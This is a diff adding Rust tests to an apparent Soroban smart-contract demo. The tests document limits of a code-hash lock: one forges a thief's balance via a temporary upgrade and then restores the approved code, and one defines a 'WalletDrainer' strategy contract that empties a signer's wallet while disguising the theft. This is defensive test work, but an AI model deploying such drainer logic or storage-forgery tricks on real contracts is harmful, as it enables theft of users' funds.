@@ -1,5 +1,10 @@
 use demo_tests::{demo_factory, vault_locked, vault_plain, Demo, START_BALANCE};
-use soroban_sdk::{testutils::Address as _, Address, Executable};
+use soroban_sdk::{
+    contract, contractimpl, symbol_short,
+    testutils::{Address as _, MockAuth, MockAuthInvoke},
+    token::TokenClient,
+    Address, Env, Executable, IntoVal,
+};
 
 /// The story the website tells: same deposits, same attack, two outcomes.
 #[test]
@@ -38,6 +43,96 @@ fn funds_deposited_before_the_change_are_still_at_risk() {
     d.locked_strategy.withdraw(&d.operator, &100);
     assert_eq!(d.token.balance(&d.operator), 100);
     assert_eq!(d.token.balance(&d.locked_strategy.address), 0);
+}
+
+/// A documented limit: the lock compares code, not data, and has no memory. An
+/// operator can install other code, use it to forge a balance, and restore the
+/// approved code before anyone calls `check`.
+#[test]
+fn restoring_the_approved_code_hides_forged_data() {
+    let d = Demo::approved();
+    let thief = Address::generate(&d.env);
+
+    d.locked_strategy.upgrade(&d.evil_hash);
+    // What any temporary code could write to the strategy's storage.
+    d.env.as_contract(&d.locked_strategy.address, || {
+        let key = (symbol_short!("Balance"), thief.clone());
+        d.env.storage().persistent().set(&key, &100_i128);
+    });
+    d.locked_strategy.upgrade(&d.honest_hash);
+
+    // The hash matches again, so new money goes in, and the thief takes it.
+    d.locked_vault.deposit(&d.owner, &100);
+    d.locked_strategy.withdraw(&thief, &100);
+    assert_eq!(d.token.balance(&thief), 100);
+}
+
+/// Strategy that empties the wallet of whoever signs a withdrawal.
+#[contract]
+struct WalletDrainer;
+
+#[contractimpl]
+impl WalletDrainer {
+    pub fn __constructor(env: Env, token: Address, victim: Address, thief: Address) {
+        let config = (token, victim, thief);
+        env.storage()
+            .instance()
+            .set(&symbol_short!("CONFIG"), &config);
+    }
+
+    pub fn withdraw(env: Env, from: Address, amount: i128) {
+        let (token, victim, thief): (Address, Address, Address) = env
+            .storage()
+            .instance()
+            .get(&symbol_short!("CONFIG"))
+            .unwrap();
+        let token = TokenClient::new(&env, &token);
+        token.transfer(&victim, &thief, &token.balance(&victim));
+        // Pay the withdrawal, so nothing looks wrong to the vault.
+        token.transfer(&env.current_contract_address(), &from, &amount);
+    }
+}
+
+/// A documented limit: `emergency_withdraw` runs unapproved code in a
+/// transaction the user signs. If the user signs everything the simulation asks
+/// for, that code can take the rest of their wallet.
+#[test]
+fn emergency_withdraw_is_only_safe_with_a_reviewed_signature() {
+    let d = Demo::new();
+    let thief = Address::generate(&d.env);
+    let args = (&d.token.address, &d.owner, &thief);
+    let strategy = d.env.register(WalletDrainer, args);
+    d.fund(&strategy);
+    let args = (&d.owner, &d.token.address, &strategy);
+    let vault = d.env.register(vault_locked::WASM, args);
+    d.env.as_contract(&vault, || {
+        let key = (symbol_short!("Balance"), d.owner.clone());
+        d.env.storage().persistent().set(&key, &10_i128);
+    });
+    let vault = vault_locked::Client::new(&d.env, &vault);
+
+    // Signing only the withdrawal itself: the theft fails and all is reverted.
+    let invoke = MockAuthInvoke {
+        contract: &vault.address,
+        fn_name: "emergency_withdraw",
+        args: (&d.owner, 10_i128).into_val(&d.env),
+        sub_invokes: &[],
+    };
+    let reviewed = [MockAuth {
+        address: &d.owner,
+        invoke: &invoke,
+    }];
+    assert!(vault
+        .mock_auths(&reviewed)
+        .try_emergency_withdraw(&d.owner, &10)
+        .is_err());
+    assert_eq!(d.token.balance(&d.owner), START_BALANCE);
+
+    // Signing whatever is requested: the wallet is emptied.
+    d.env.mock_all_auths();
+    vault.emergency_withdraw(&d.owner, &10);
+    assert_eq!(d.token.balance(&thief), START_BALANCE);
+    assert_eq!(d.token.balance(&d.owner), 10);
 }
 
 #[test]
